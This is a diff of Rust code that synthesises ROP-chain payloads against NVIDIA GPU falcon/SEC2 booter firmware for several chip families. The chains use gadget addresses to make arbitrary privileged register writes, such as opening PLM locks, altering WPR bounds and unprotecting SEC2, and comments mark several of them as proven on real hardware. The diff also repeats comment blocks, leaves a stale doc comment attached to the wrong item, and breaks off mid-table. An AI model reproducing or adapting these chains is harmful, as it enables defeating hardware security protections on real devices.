@@ -36,6 +36,8 @@ pub struct Geometry {
     pub gad_teardown: u32,
     /// the post-teardown token
     pub gad_token: u32,
+    /// the park (self-loop) gadget - the walk's terminal
+    pub gad_park: u32,
     pub tail_base: u32,
     pub tail: TailBlock,
     pub token_value: u32,
@@ -84,6 +86,7 @@ impl Geometry {
             gad_write: 0x10B9,
             gad_teardown: 0x7C43,
             gad_token: 0xCBD,
+            gad_park: 0x7EA4,
             tail_base: 0xFF80,
             token_value: 0xFFFF, // main_sp + 0xF
             scratch_1700: 7,
@@ -123,6 +126,7 @@ impl Geometry {
     pub fn tu11x() -> Self {
         let mut g = Self::tu102();
         g.tail.b6c = 0x7E9A; // park
+        g.gad_park = 0x7E9A;
         g
     }
 }
@@ -140,18 +144,11 @@ pub fn synth(writes: &[(u32, u32)], geo: &Geometry) -> Vec<u8> {
         assert!(off + 4 <= geo.payload_size, "put {dmem:#x} outside the image");
         p[off..off + 4].copy_from_slice(&v.to_le_bytes());
     };
+    fill_scratch_and_live(&mut put, geo, writes[0]);
 
-    // scratch
-    put(0x1700, geo.scratch_1700);
-
-    // live frame (the waiter's): r3 slot = guard, r1 = value, r0 = addr,
-    // the return slot = the first gadget
-    let lf = geo.live_frame;
-    put(lf, geo.guard);
-    put(lf + 8, writes[0].1);
-    put(lf + 0xC, writes[0].0);
-    put(lf + 0x14, geo.gad_write);
-
+    // chain frames: frame i carries write i+1's operands and the gadget
+    // that leads to it; the last frame's gadget = the teardown, patched
+    // to the post-teardown token
     // chain frames: frame i carries write i+1's operands and the gadget
     // that leads to it; the last frame's gadget = the teardown, patched
     // to the post-teardown token
@@ -206,6 +203,17 @@ pub fn synth(writes: &[(u32, u32)], geo: &Geometry) -> Vec<u8> {
     p
 }
 
+/// fill + scratch + live frame — shared by the per-family stock chains.
+fn fill_scratch_and_live(put: &mut dyn FnMut(u32, u32), geo: &Geometry, w0: (u32, u32)) {
+    // (the caller pre-filled the image; only the scratch + live frame here)
+    put(0x1700, geo.scratch_1700);
+    let lf = geo.live_frame;
+    put(lf, geo.guard);
+    put(lf + 8, w0.1);
+    put(lf + 0xC, w0.0);
+    put(lf + 0x14, geo.gad_write);
+}
+
 /// The GA-line/Ada payloads use a different frame grammar (the GA-line
 /// booter's own epilogue shapes); their goldens are explicit put-lists
 /// over the same 0x19c fill with the write-chain slots parameterized.
@@ -253,6 +261,162 @@ pub fn synth_ga102(writes: &[(u32, u32)]) -> Vec<u8> {
     p
 }
 
+/// GA102 pivot splice: the bendy2/90HX-stockflow single-write chain
+/// extended to 2 writes through the teardown cascade (the in-window lane;
+/// the GA102 pitch cycle is writer(0x1101) -> popper(0x860 delivers V via
+/// r0) -> token(0xd44 moves V to r10, pops A) -> form-args(0x1fce sets
+/// r11=V/r10=A) -> writer(0x1101), 0x50-byte Wsp pitch, replay-verified
+/// 2026-11-30: both writes decode through the fuse window + teardown).
+/// The writer-tail cargo slot ([Wsp-0x08]) is self-clobbered by the
+/// writer's entry mpush, so V rides the popper's r0 slot instead.
+/// writes[0] must be the field-proven PLM flip (0x823804 <- 0xffffffff -
+/// the window words carry it structurally); writes[1] is free. Capacity
+/// = 2 (the pitch ends at 0xF9E8; a second pitch overflows the payload
+/// top - more needs the secondary-base pivot, a separate design step).
+pub fn synth_ga102_writes(writes: &[(u32, u32)]) -> Vec<u8> {
+    assert!(
+        (1..=2).contains(&writes.len()),
+        "ga102 in-window capacity is 2 writes (3+ uses the base-pivot lane)"
+    );
+    assert!(
+        writes[0] == (0x823804, 0xffff_ffff),
+        "ga102 pivot writes[0] must be the PLM flip 0x823804=0xffffffff (the window words carry it structurally)"
+    );
+    let mut p = synth_ga102(&writes[..1]);
+    let mut put = |off: u32, v: u32| {
+        let o = off as usize;
+        assert!(o + 4 <= V67_SIZE);
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    if writes.len() == 2 {
+        let (a2, v2) = writes[1];
+        put(0xF978, 0); // writer-tail cargo slot (self-clobbered, dead)
+        put(0xF980, 0x860); // writer-1 tail route -> popper
+        put(0xF984, 0); // popper r6
+        put(0xF988, 0); // popper r5
+        put(0xF98C, 0); // popper r4
+        put(0xF990, 0); // popper r3
+        put(0xF994, 0); // popper r2
+        put(0xF998, 0); // popper r1
+        put(0xF99C, v2); // popper r0 = V2 (the value delivery)
+        put(0xF9A0, 0); // popper pad
+        put(0xF9A4, 0xD44); // popper pc -> token
+        put(0xF9A8, 0); // token r3
+        put(0xF9AC, 0); // token r2
+        put(0xF9B0, 0); // token r1
+        put(0xF9B4, a2); // token r0 = A2 (the addr delivery)
+        put(0xF9B8, 0); // token pad
+        put(0xF9BC, 0x1FCE); // token pc -> form-args
+        put(0xF9C0, 0); // form r2
+        put(0xF9C4, 0); // form r1
+        put(0xF9C8, 0); // form r0 cargo
+        put(0xF9CC, 0); // form pad
+        put(0xF9D0, 0x1101); // form pc -> writer-2
+        put(0xF9D4, 0xD52); // writer-2 tail route -> teardown
+    }
+    p
+}
+
+/// The GA102 base-pivot lane (2026-11-30, replay-verified 3 writes): the
+/// writer-1 tail route points at the large-negative-imm popper
+/// `mpopaddret $r0 -0x1344` @0x699e (census hit). The pivot pop reads
+/// r0 <- [Wsp+4] (V2 rides into r10 via the token at the landing),
+/// pc <- [Wsp+0x10] (the landing route = the token 0xd44), and
+/// sp -> Wsp+0xC-0x1344 = DMEM 0xEC48 - the landing, in the free-fill
+/// region, ABOVE the 0xC000-class stack-underflow prior. The secondary
+/// pitch grid (21-word units @ 0x54, the same popper/token/form-args/
+/// writer cycle as the in-window lane, anchored at the popper route slot)
+/// then walks upward toward the window, delivering writes[1..].
+///
+/// Replay-verified for 3 writes and for the full 59-write capacity
+/// (the bisect pin). FIELD-PROVEN on GA106 2026-11-30 (attempt B6):
+/// depth59 delivered 59/59 - the loader's pre-FLR WITNESS read caught
+/// 0xc0de2019, the exact full-traversal value. The landing-height
+/// question is closed (the grid walks green at both the EC48/EC74
+/// landing and the B2/B4 boots; the canary zeros there = the post-walk
+/// erase race, not non-delivery).
+pub fn synth_ga102_pivot(writes: &[(u32, u32)]) -> Vec<u8> {
+    assert!(
+        (2..=GA102_PIVOT_MAX_WRITES).contains(&writes.len()),
+        "ga102 base-pivot capacity is 2..={GA102_PIVOT_MAX_WRITES} writes (writes[0] in-window + {} secondary pitches; interp-proven, see the const doc)",
+        GA102_PIVOT_MAX_WRITES - 1
+    );
+    assert!(
+        writes[0] == (0x823804, 0xffff_ffff),
+        "ga102 pivot writes[0] must be the PLM flip 0x823804=0xffffffff (the window words carry it structurally)"
+    );
+    let mut p = synth_ga102(&writes[..1]);
+    let mut put = |off: u32, v: u32| {
+        let o = off as usize;
+        assert!(o + 4 <= V67_SIZE, "ga102 pivot word {off:#x} outside the image");
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    // writer-1 tail splice: route -> the -0x1344 pivot popper; the pivot
+    // pop's r0 slot [Wsp+4] carries V2; its pc slot [Wsp+0x10] routes to
+    // the token at the landing.
+    put(0xF978, 0); // writer-tail cargo (dead)
+    put(0xF980, 0x699E); // route -> mpopaddret $r0 -0x1344
+    put(0xF984, writes[1].1); // pivot pop r0 = V2
+    put(0xE644, 0xD44); // pivot pop pc = token (at the landing EC48)
+    // landing (sp = DMEM EC48 = payload E648, the +0x600 copy mapping): the
+    // token's pop reads
+    // r0 <- [EC54] = A2 and pc <- [EC5C] = form-args; the form tail then
+    // routes to writer-2 (entry sp = EC74 = payload E074).
+    put(0xE654, writes[1].0); // token r0 = A2
+    put(0xE65C, 0x1FCE); // token pc = form-args
+    put(0xE670, 0x1101); // form pc = writer-2
+    put(0xE674, 0x860); // writer-2 route = popper (mid-chain)
+    // mid-chain units: writer-k's tail route = the popper (delivering V/A
+    // for write-{k+1}) until the last writer, whose route = the teardown.
+    // Each unit: route word, popper frame (r6..r1 zeros, r0 = V, pad,
+    // pc = token), token frame (r3..r1 zeros, r0 = A, pad, pc = form),
+    // form frame (r2/r1/r0/pad zeros, pc = the next writer), pitch 0x54.
+    for k in 2..=writes.len() {
+        let rk = 0xE674u64 + 0x54 * (k as u64 - 2);
+        let is_last_writer = k == writes.len();
+        put(rk as u32, if is_last_writer { 0xD52 } else { 0x860 });
+        if is_last_writer {
+            continue;
+        }
+        put((rk + 4) as u32, 0); // popper r6
+        put((rk + 8) as u32, 0); // popper r5
+        put((rk + 0xC) as u32, 0); // popper r4
+        put((rk + 0x10) as u32, 0); // popper r3
+        put((rk + 0x14) as u32, 0); // popper r2
+        put((rk + 0x18) as u32, 0); // popper r1
+        put((rk + 0x1C) as u32, writes[k].1); // popper r0 = V_{k+1}
+        put((rk + 0x20) as u32, 0); // popper pad
+        put((rk + 0x24) as u32, 0xD44); // popper pc -> token
+        put((rk + 0x28) as u32, 0); // token r3
+        put((rk + 0x2C) as u32, 0); // token r2
+        put((rk + 0x30) as u32, 0); // token r1
+        put((rk + 0x34) as u32, writes[k].0); // token r0 = A_{k+1}
+        put((rk + 0x38) as u32, 0); // token pad
+        put((rk + 0x3C) as u32, 0x1FCE); // token pc -> form-args
+        put((rk + 0x40) as u32, 0); // form r2
+        put((rk + 0x44) as u32, 0); // form r1
+        put((rk + 0x48) as u32, 0); // form r0
+        put((rk + 0x4C) as u32, 0); // form pad
+        put((rk + 0x50) as u32, 0x1101); // form pc -> writer_{k+1}
+    }
+    p
+}
+
+/// The GA102 base-pivot lane (2026-11-30 design): the writer-1 tail route
+/// points at the large-negative-imm popper `mpopaddret $r0 -0x1344`
+/// @0x699e (census hit). The pivot pop reads r0 <- [Wsp+4] (the value V2
+/// rides into r10 via the token at the landing), pc <- [Wsp+0x10] (the
+/// landing route = the token 0xd44), and sp -= 0x133C, landing the walk at
+/// DMEM 0xEC48 (payload 0xE648 - the +0x600 copy mapping; the old
+/// "payload E048" label was a stale -0xC00 note) - in the free-fill region, ABOVE the
+/// 0xC000-class stack-underflow prior. The secondary pitch grid (the same
+/// 21-word 0x54 cycle as the in-window lane) then walks upward toward the
+/// window, delivering writes[1..] through the same
+/// popper/token/form-args/writer cycle. Capacity 59 total writes (write-1
+/// in-window + ~74 secondary pitches under the 0xF938 window start).
+/// FIELD-UNPROVEN: the landing height vs the GA102 stack-underflow guard
+/// (TU102 prior: ~0xC000) is the open question - the depth instrument
+/// answers it (pivot payloads at both landing heights).
 /// AD102: the four-PLM chain ((0x1fa7cc, 0xfffff0ff), (0x9a0148, 0xffffffff),
 /// (0x1fa7c4, 0xffffffff), (0x823804, 0xffffffff)), mailbox `marker`,
 /// the 0x31b5/0x771e close-out pair. With the stock marker (0x67b00001)
@@ -304,7 +468,724 @@ pub fn synth_ad102(writes: &[(u32, u32)], marker: u32) -> Vec<u8> {
     p
 }
 
+// ---- The recipes.c six-write grammar (2026-11-30) -------------------
+// Petri Krohn's direct-entry six-write chains (gpu-unlock
+// kernel/gpu_unlock/recipes.c), replay-verified END-TO-END on the pinned
+// 610.x assets for all three families (tests/recipes6_probe.rs): the
+// entry rides the stock $r3-form epilogue pop (entry frame: r3 = canary
+// ptr, r1 = V1 @-0x10, r0 = A1 @-0xC, pc = the body route @+0x14), the
+// write body is re-entered at its canary-save prologue (A/V delivered
+// via r0/r1, the parameter shuffle skipped; the body saves r9 - the
+// fill/canary constant on the real flow - into the frame's canary slot,
+// so the uniformity check passes structurally), and the writer tail
+// self-delivers the next frame's A/V at a 0x18 stride - one 0x18 frame
+// per write, no popper/token/form gadgets. In-window capacity exactly
+// 6 (frame 7 would need 0x1000c > DMEM top). FIELD-PROVEN on silicon
+// for ga102 (GA106 attempt B5: 6/6 delivered, canary-pre readback) and
+// ad102 (AD107 10de:28e0 G614JV 4060L first shot 2026-11-30: mailbox0=0x67b00001 =
+// full six-write walk + marker publish + clean exit, pre-FLR WITNESS
+// 0x1480/0x1484/0x1488 = 0xc0de0103/04/05; docs/evidence/ad107-28e0/) -
+// the AD10x chain is family-portable (AD102 assets + grammar, AD107
+// die). FIELD-FAILED on tu102 (attempts 12-14, small-WPR meta surface);
+// the per-family entry epilogue addresses below are this build's
+// (recipes.c's published 0x686 does not decode here).
+
+/// Capacity of the six-write grammar: exactly six write frames fit
+/// between the entry frame and the DMEM top.
+pub const SIX_MAX_WRITES: usize = 6;
+
+/// Pad a write chain to the six frame slots by repeating the last entry
+/// (the kmod batching semantic: the driver "repeats the last entry to
+/// fill" each six-frame launch).
+pub fn six_pad(writes: &[(u32, u32)]) -> [(u32, u32); SIX_MAX_WRITES] {
+    assert!(
+        !writes.is_empty() && writes.len() <= SIX_MAX_WRITES,
+        "the six-write grammar takes 1..=6 writes (got {})",
+        writes.len()
+    );
+    let last = *writes.last().unwrap();
+    let mut w = [(0u32, 0u32); SIX_MAX_WRITES];
+    for (i, slot) in w.iter_mut().enumerate() {
+        *slot = writes.get(i).copied().unwrap_or(last);
+    }
+    w
+}
+
+/// TU102 six-write chain, v3 dispatch contract (2026-11-30 bench).
+/// THE REAL DISPATCH POP = $r2-FORM AT sp=0xFF40 (r2←[FF40], r1←[FF44],
+/// r0←[FF48], pc←[FF4C], stride 0x10): proven by the stockflow 10w
+/// (today-green) whose entry frame sits at FF40/FF4C, and by attempts
+/// 12/13 - the FF38-$r3 layout fired write-1 into a garbage fuse row
+/// (PLM stayed closed) then spun in the 0x6521 SE/CSB handshake. The
+/// small-WPR meta shifts the booter's dispatch stack by 8 bytes vs the
+/// big-WPR era the stock golden (b0ec9029) was proven in.
+/// Completion = the golden's own proven cascade shape: frame-6 carries
+/// r0=1 and routes to 0x1f89 (the shuffle: r10←r0, then its canary
+/// check passes with the uniform fill, then the $r2 pop at 0x1f96) →
+/// frame-7 @0xffe0 routes to 0x7ea4 (r0←r10=1, r10=3, lcall 0xccb) -
+/// the exact pre-0x7ea4 register state the stock golden constructs.
+/// Fill = 0x4a7 (the stock golden's canary constant; the TU body's
+/// check reads [r3=0x6140] = the fill and compares the saved r9, which
+/// mirrors the fill at dispatch).
+/// Shared TU10x six-write body: the v3 $r2 dispatch contract, with the
+/// clean-handoff exit gadget as the only per-die parameter. TU102 exits
+/// through 0x7EA4 (constructs the cleanup argument r10=3 internally);
+/// TU116's twin 0x7E9A takes it from the stack word [sp+8] instead
+/// (`exit_arg` plants it at payload 0xF9F8).
+fn synth_six_tu10x(writes: &[(u32, u32)], exit_pc: u32, exit_arg: Option<u32>) -> Vec<u8> {
+    let writes = six_pad(writes);
+    let mut p = vec![0u8; V67_SIZE];
+    let fill = 0x4A7u32.to_le_bytes();
+    for w in p.chunks_exact_mut(4) {
+        w.copy_from_slice(&fill);
+    }
+    let mut put = |off: u32, v: u32| {
+        let o = off as usize;
+        assert!(o + 4 <= V67_SIZE, "six-tu10x word {off:#x} outside the image");
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    put(0x1100, 7);
+    // entry frame @FF40, $r2 dispatch contract
+    put(0xF944, writes[0].1); // r1 = V1
+    put(0xF948, writes[0].0); // r0 = A1
+    put(0xF94C, 0x10B9); // pc -> write body
+    // frames 1..5 @FF50+0x18k: the writer tail ($r3 0x4, stride 0x18)
+    // self-delivers V/A from the popped r1/r0 slots
+    for k in 0..5u32 {
+        let base = 0xF950 + 0x18 * k;
+        put(base, 0x6140); // frame k: r3 (the body's canary-check pointer)
+        put(base + 0x14, 0x10B9); // frame k: ret -> write body
+    }
+    // frame 6 @FFC8: r0 = 1, pc -> the 0x1f89 shuffle (r10<-r0) whose
+    // continuation pops frame 7 in the $r2 shape
+    put(0xF9C8, 0x6140); // frame 6: r3
+    put(0xF9D4, 1); // frame 6: r0 = 1 (the completion argument)
+    put(0xF9DC, 0x1F89); // frame 6: ret -> shuffle + $r2 pop
+    // frame 7 @FFE0 ($r2 shape: 3 regs popped, sp+=4, pc read at +0x10):
+    // pc -> the clean handoff exit
+    put(0xF9F0, exit_pc);
+    if let Some(v) = exit_arg {
+        // the TU116 exit tail (0x7eaa) reads its cleanup argument from
+        // [sp+8] = DMEM 0xFFF8 (TU102 constructs r10=3 internally)
+        put(0xF9F8, v);
+    }
+    // slots: write-1 rides the entry pop (r1@FF44=V1, r0@FF48=A1), frames
+    // 1..5 carry writes 2..6 in their popped r1/r0 slots (+8/+0xC)
+    for k in 1..6usize {
+        let base = 0xF950 + 0x18 * (k as u32 - 1);
+        put(base + 8, writes[k].1); // r1 = V_{k+1}
+        put(base + 0xC, writes[k].0); // r0 = A_{k+1}
+    }
+    p
+}
+
+/// TU102 six-write chain, v3 dispatch contract (2026-11-30 bench).
+/// THE REAL DISPATCH POP = $r2-FORM AT sp=0xFF40 (r2←[FF40], r1←[FF44],
+/// r0←[FF48], pc←[FF4C], stride 0x10): proven by the stockflow 10w
+/// (today-green) whose entry frame sits at FF40/FF4C, and by attempts
+/// 12/13 - the FF38-$r3 layout fired write-1 into a garbage fuse row
+/// (PLM stayed closed) then spun in the 0x6521 SE/CSB handshake. The
+/// small-WPR meta shifts the booter's dispatch stack by 8 bytes vs the
+/// big-WPR era the stock golden (b0ec9029) was proven in.
+/// Completion = the golden's own proven cascade shape: frame-6 carries
+/// r0=1 and routes to 0x1f89 (the shuffle: r10←r0, then its canary
+/// check passes with the uniform fill, then the $r2 pop at 0x1f96) →
+/// frame-7 @0xffe0 routes to 0x7ea4 (r0←r10=1, r10=3, lcall 0xccb) -
+/// the exact pre-0x7ea4 register state the stock golden constructs.
+/// Fill = 0x4a7 (the stock golden's canary constant; the TU body's
+/// check reads [r3=0x6140] = the fill and compares the saved r9, which
+/// mirrors the fill at dispatch).
+pub fn synth_six_tu102(writes: &[(u32, u32)]) -> Vec<u8> {
+    synth_six_tu10x(writes, 0x7EA4, None)
+}
+
+/// TU11x (TU116) six-write chain: the TU102 v3 dispatch contract with the
+/// exit swapped to the TU116 twin. Shape-verified on TU116_sec_plain
+/// (2026-11-30): body 0x10b9 / shuffle 0x1f89 / cleanup entry 0x1bdc (=
+/// TU102 0xccb) / writer tail 0x10ff all decode instruction-identical;
+/// 0x7ea4 decodes as unrelated code (the same one-word divergence the
+/// pinned TU11x golden carries in its park slot: 0x7e9a). The TU116 exit
+/// (0x7e9a: r0←r10; lbra 0x7eaa) reads the cleanup argument from the
+/// stack word [sp+8] instead of constructing r10=3 - planted as 3.
+/// Replay-pinned on TU116_image_dbg[..0x100]+sec_plain
+/// (tests/recipes6_probe.rs). FIELD-UNPROVEN: no TU11x silicon round yet.
+pub fn synth_six_tu11x(writes: &[(u32, u32)]) -> Vec<u8> {
+    synth_six_tu10x(writes, 0x7E9A, Some(3))
+}
+
+/// GA102 six-write chain (fill 0x19c, entry = the $r3 epilogue 0x1156
+/// at sp=0xff3c - the published 0x686 does not decode in this build,
+/// body = 0x1110, completion = 0x576b SE/CSB handshake -> 0x84c8 ->
+/// 0xd52 -> 0x81ee clean exit).
+pub fn synth_six_ga102(writes: &[(u32, u32)]) -> Vec<u8> {
+    let writes = six_pad(writes);
+    let mut p = vec![0u8; V67_SIZE];
+    let fill = GA_FILL.to_le_bytes();
+    for w in p.chunks_exact_mut(4) {
+        w.copy_from_slice(&fill);
+    }
+    let mut put = |off: u32, v: u32| {
+        let o = off as usize;
+        assert!(o + 4 <= V67_SIZE, "six-ga102 word {off:#x} outside the image");
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    put(0x1100, 7);
+    put(0xF93C, 0x6140); // entry r3 = canary ptr
+    put(0xF950, 0x1110); // entry pc -> write body
+    for k in 0..5u32 {
+        let base = 0xF954 + 0x18 * k;
+        put(base, 0x6140); // frame k: r3
+        put(base + 0x14, 0x1110); // frame k: ret -> write body
+    }
+    put(0xF9CC, 0x6140); // frame 6: r3 (unused by cleanup)
+    put(0xF9D8, 3); // frame 6: r0 = 3 for 0xd52
+    put(0xF9E0, 0x576B); // frame 6: ret -> SE/CSB handshake
+    put(0xF9E4, 0x84C8); // cleanup: r10 = r0 = 3, ret 0xd52
+    put(0xF9F0, 0x0D52); // cleanup: final pass
+    put(0xF9F4, 0x81EE); // HS clean exit
+    put(0xF944, writes[0].1); // entry r1 = V1
+    put(0xF948, writes[0].0); // entry r0 = A1
+    for k in 1..6usize {
+        let base = 0xF954 + 0x18 * (k as u32 - 1);
+        put(base + 8, writes[k].1); // r1 = V_{k+1}
+        put(base + 0xC, writes[k].0); // r0 = A_{k+1}
+    }
+    p
+}
+
+/// AD102 six-write chain (fill 0x19c, entry = writer tail 0x25c4 at
+/// sp=0xff3c - the published 0x1e02 is a $r6-form popper in this build,
+/// body = 0x257e (the fwmap mapping, instruction-level 1:1 with the
+/// GA102 body), canary ptr 0x5f50, completion = the stock marker exit
+/// 0x7a02 (r10 <- r0) -> 0x31b5 (mailbox publish) -> 0x771e clean
+/// exit; pair with the stock marker 0x67b00001).
+pub fn synth_six_ad102(writes: &[(u32, u32)]) -> Vec<u8> {
+    let writes = six_pad(writes);
+    let mut p = vec![0u8; V67_SIZE];
+    let fill = AD_FILL.to_le_bytes();
+    for w in p.chunks_exact_mut(4) {
+        w.copy_from_slice(&fill);
+    }
+    let mut put = |off: u32, v: u32| {
+        let o = off as usize;
+        assert!(o + 4 <= V67_SIZE, "six-ad102 word {off:#x} outside the image");
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    put(0x1100, 7);
+    put(0xF93C, 0x5F50); // entry r3 = canary ptr
+    put(0xF950, 0x257E); // entry pc -> write body
+    for k in 0..5u32 {
+        let base = 0xF954 + 0x18 * k;
+        put(base, 0x5F50); // frame k: r3
+        put(base + 0x14, 0x257E); // frame k: ret -> write body
+    }
+    put(0xF9CC, 0x5F50); // frame 6: r3
+    put(0xF9D8, MARKER_AD102); // frame 6: r0 = completion marker
+    put(0xF9E0, 0x7A02); // frame 6: ret -> marker gadget
+    put(0xF9EC, 0x31B5); // marker gadget: publish I[0x1000]
+    put(0xF9F0, 0x771E); // HS clean exit
+    put(0xF944, writes[0].1); // entry r1 = V1
+    put(0xF948, writes[0].0); // entry r0 = A1
+    for k in 1..6usize {
+        let base = 0xF954 + 0x18 * (k as u32 - 1);
+        put(base + 8, writes[k].1); // r1 = V_{k+1}
+        put(base + 0xC, writes[k].0); // r0 = A_{k+1}
+    }
+    p
+}
+
+/// The six-write dispatcher (`--gate six`): per-family synthesis of the
+/// recipes.c direct-entry grammar.
+pub fn synth_six(family: &str, writes: &[(u32, u32)]) -> Vec<u8> {
+    match family {
+        "tu102" => synth_six_tu102(writes),
+        "tu11x" => synth_six_tu11x(writes),
+        "ga102" => synth_six_ga102(writes),
+        "ad102" => synth_six_ad102(writes),
+        other => panic!("six-write grammar is not defined for family '{other}'"),
+    }
+}
+
+/// AD102 zero-write walk-health probe (`--gate dive`, 2026-11-30). The
+/// entry window matches the FIELD-PROVEN four-write shape (entry token
+/// 0x33FC @sp=0xFF40, V-popper 0x21B2, A1@0xFF60), but the token's route
+/// word @0xFF7C is hijacked to the unique negative-imm popper
+/// `mpopaddret $r11 -0x57` @0xCD5 BEFORE any PRI write fires: the walk
+/// then descends a planted ladder of 0xCD5 landings (net stride -0x23 per
+/// hop, byte phase cycling through all mod-4 classes - each landing is an
+/// explicit byte-level plant, the fill stays the stock 0x19C so a
+/// divergent pc parks in the observable spin instead of running away),
+/// terminates on a token (the final hop's r0 pop carries the stock
+/// mailbox marker into it), publishes through 0x31B5 (I[0x1000]) and
+/// exits through 0x771E (the stock DMEM scrub + clean exit). Readback
+/// contract: the marker in SEC2 mailbox 0 with zero fuse-window triplets
+/// = the overflow DMA, the ROP entry, the ladder mechanics AND the -0x57
+/// stride all work on silicon; the ladder depth is the per-die
+/// stack-underflow bound instrument (the CMP50 lesson: each die's
+/// constraint floor must be measured, not assumed).
+/// FIELD-FAILED on AD107 silicon (2026-11-30, dive40+dive457 byte-identical
+/// deaths at the FIRST hop): the falcon pc fetch from DMEM masks the low 2
+/// bits - the landing word at L=0xFF59 (all 1/2/3 mod-4 phases are forced
+/// by the odd -0x27 stride) reads phase-shifted bytes, EXCI latched
+/// 0x00acd59c ~= the [FF58] misread 0x000CD59C, and the core died in a
+/// fault stop (CPUCTL=0, no HALT flag) before any PRI write. The ladder
+/// cannot execute even one hop; the depth-bound instrument is primitive-
+/// dead on this family, and the pivot closure gains a fifth wall (the
+/// alignment wall) upstream of the four design walls. Kept for future
+/// booter builds / other families whose fetch-alignment semantics may
+/// differ (untested there).
+#[deprecated(note = "FIELD-FAILED on AD107: the falcon pc fetch from DMEM is 4-byte aligned; odd-stride landings misread - see docs/evidence/ad107-28e0/dive-verdict-FIRSTHOP-DEAD.md")]
+pub fn synth_ad102_dive(dive_hops: usize) -> Vec<u8> {
+    assert!(
+        dive_hops >= 2,
+        "the dive needs at least two hops (the completion must clear the entry window)"
+    );
+    const FLOOR: u32 = 0xC100; // the TU102 CMP50 stack-underflow prior
+    let first_landing: u32 = 0xFF59; // S_1=0xFF80 -> L_1 = 0xFF80-0x27
+    let last_landing = first_landing - 0x23 * (dive_hops as u32 - 1);
+    assert!(
+        last_landing >= FLOOR,
+        "dive_hops {dive_hops} lands at {last_landing:#x}, below the {FLOOR:#x} underflow prior"
+    );
+    let mut p = vec![0u8; V67_SIZE];
+    let fill = AD_FILL.to_le_bytes();
+    for w in p.chunks_exact_mut(4) {
+        w.copy_from_slice(&fill);
+    }
+    // byte-level plant (landings cycle through all mod-4 phases)
+    let mut put_word = |dmem: u32, v: u32| {
+        let off = (dmem - 0x600) as usize;
+        assert!(off + 4 <= V67_SIZE, "dive word {dmem:#x} outside the image");
+        p[off..off + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    // entry window (the four-write shape, write-1 never fires)
+    put_word(0xFF48, AD_FILL); // V1 slot: never consumed as a value
+    put_word(0xFF50, 0x21B2); // entry route: the V-popper
+    put_word(0xFF60, AD_FILL); // A1 slot: never consumed as a value
+    put_word(0xFF68, 0x33FC); // popper route: the token
+    put_word(0xFF7C, 0xCD5); // token route: HIJACK - dive before write-1
+    // the ladder: explicit landings, stock fill everywhere else
+    for k in 0..dive_hops as u32 {
+        put_word(first_landing - 0x23 * k, 0xCD5);
+    }
+    // completion: the final hop's 12-register pop resets r9 to the fill
+    // word while r15 keeps its entry value - the canary pair is unequal,
+    // so the form gadget 0x7A02 must run first (it reloads r15 from the
+    // frame word at L_f+8 and r9 from D[0x5f50]; both are the fill
+    // constant, so the check passes with no entry-state assumption).
+    // Chain: hop r0 pop (L_f+0x53) -> form `mov $r10 $r0` = marker;
+    // form routes straight to 0x31B5 (r11 <- r10, publish I[0x1000],
+    // its canary save clobbers the form route word at L_f+0xc AFTER
+    // consumption - benign) and 0x31B5's tail (pc <- its own entry-sp
+    // word) lands the 0x771E clean exit. The completion spans 20 bytes
+    // (L_f..L_f+0x14), under the 0x23 hop stride, so it never corrupts
+    // the previous landing word; min hops = 2 keeps it clear of the
+    // entry-window live words.
+    put_word(last_landing, 0x7A02); // final landing: the form
+    put_word(last_landing + 8, AD_FILL); // the form's canary word (the
+    // landing phases are unaligned mod 4, so the phase-shifted fill
+    // reads as garbage - plant the exact canary constant)
+    put_word(last_landing + 0xC, 0x31B5); // form route: the publisher
+    put_word(last_landing + 0x10, 0x771E); // publisher tail: clean exit
+    put_word(last_landing + 0x53, MARKER_AD102); // the hop's r0 delivery
+    p
+}
+
 /// All supported families (single source for CLI validation and tests).
+/// The CMP50 stockflow construction, recovered from their GPL-2.0 driver
+/// patch (reference/cmp50hx-unlock, 01-cmp50-stockflow.patch) and FIELD-PROVEN
+/// on the TU106 bench 2026-11-30 (docs/evidence/tu106-1f07/pivot-attempts/
+/// attempt5-l3-cmp50-SUCCESS.log): fill = 0xCBD (the token gadget as filler -
+/// every unplaced slot decodes to benign executable code), then this table of
+/// explicit words. The chain performs ~12 MMIO writes in one payload: FEAT
+/// PLM open, SS0, pivot to the secondary stack at DMEM 0xC100 (pop-r0-r6
+/// loads r6, then mov $sp $r6 at 0x64EC), SS1, FEAT relock, XP3G PLM0 open +
+/// 3 policy writes, WPR2 HI/LO, SEC2 unprotect x2 - the pivot architecture's
+/// proof payload.
+pub const PIVOT_STOCKFLOW_WORDS: [(u32, u32); 159] = [
+    (0x00000, 0x00020001),
+    (0x00880, 0x00000344),
+    (0x00884, 0x00000001),
+    (0x01100, 0x0000000F),
+    (0x0BB04, 0x000005FF),
+    (0x0BB08, 0x0000FF3C),
+    (0x0BB0C, 0x00000000),
+    (0x0BB10, 0x00000000),
+    (0x0BB14, 0x00000000),
+    (0x0BB18, 0x00000000),
+    (0x0BB1C, 0x00000000),
+    (0x0BB20, 0x00000008),
+    (0x0BB2C, 0x00000000),
+    (0x0BB30, 0x00000000),
+    (0x0BB34, 0x00000000),
+    (0x0BB38, 0x0040966C),
+    (0x0BB40, 0x00001F89),
+    (0x0BB44, 0x00000000),
+    (0x0BB48, 0x00000000),
+    (0x0BB4C, 0xFFFFFF8F),
+    (0x0BB54, 0x000010AA),
+    (0x0BB5C, 0x00000000),
+    (0x0BB60, 0x00000000),
+    (0x0BB64, 0x00000000),
+    (0x0BB68, 0x00409650),
+    (0x0BB70, 0x00001F89),
+    (0x0BB74, 0x00000000),
+    (0x0BB78, 0x00000000),
+    (0x0BB7C, 0xFFFFFFFF),
+    (0x0BB84, 0x000010AA),
+    (0x0BB8C, 0x00000000),
+    (0x0BB90, 0x00000000),
+    (0x0BB94, 0x00000000),
+    (0x0BB98, 0x0008E1B0),
+    (0x0BBA0, 0x00001F89),
+    (0x0BBA4, 0x00000000),
+    (0x0BBA8, 0x00000000),
+    (0x0BBAC, 0x00000001),
+    (0x0BBB4, 0x000010AA),
+    (0x0BBBC, 0x00000000),
+    (0x0BBC0, 0x00000000),
+    (0x0BBC4, 0x00000000),
+    (0x0BBC8, 0x0008E110),
+    (0x0BBD0, 0x00001F89),
